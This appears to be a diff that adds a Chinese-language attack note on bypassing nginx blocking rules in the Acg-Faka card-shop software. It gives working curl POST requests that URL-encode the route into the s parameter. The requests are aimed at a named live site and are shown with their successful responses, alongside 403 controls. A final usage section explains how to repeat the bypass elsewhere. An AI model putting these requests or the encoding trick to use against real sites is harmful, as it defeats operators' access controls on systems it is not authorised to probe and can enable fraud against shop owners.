@@ -1,0 +1,19 @@
+# 触发条件
+- 应用入口为 /index.php，路由参数 s（Acg-Faka/异次元发卡 kernel：Kernel.php `$_GET['s'] = $_GET['s'] ?? ...`；Request.php `$uri = $_GET['s']`）。
+- nginx 用 `$request_uri`/`$args` 做正则拦 POST（例如 `index/(stock|valuation|pay)`），未对 s 值解码。
+- 直接 POST /user/api/index/Pay、/Valuation、加尾斜杠/分号/大写均 403。
+
+# 验证过的请求（chaoge168.com，2026-11-09）
+curl -s -X POST 'https://TARGET/index.php?s=%2Fuser%2Fapi%2Findex%2Fvaluation' \
+  -H 'Content-Type: application/x-www-form-urlencoded' --data 'item_id=53&num=1'
+→ 200 {"code":200,"data":{"price":"39.90"}}
+
+curl -s -X POST 'https://TARGET/index.php?s=%2Fuser%2Fapi%2Findex%2Fpay' -d 'itemId=53'
+→ 200 {"code":200,"data":[{"id":3,"handle":"UsdtManual"},{"id":5,"handle":"Epay"}]}
+
+# 对照
+POST /user/api/index/Valuation（未编码 s / 直接路径）→ 403 nginx 146B
+GET  /user/api/index/pay → 200（仅 GET 绕过）
+
+# 用法
+把完整 action 路径 URL 编码（/ → %2F）放进 s；URI 用 /index.php 或任意未被 nginx 规则覆盖的路径。GET 无需编码也可直接同路径。
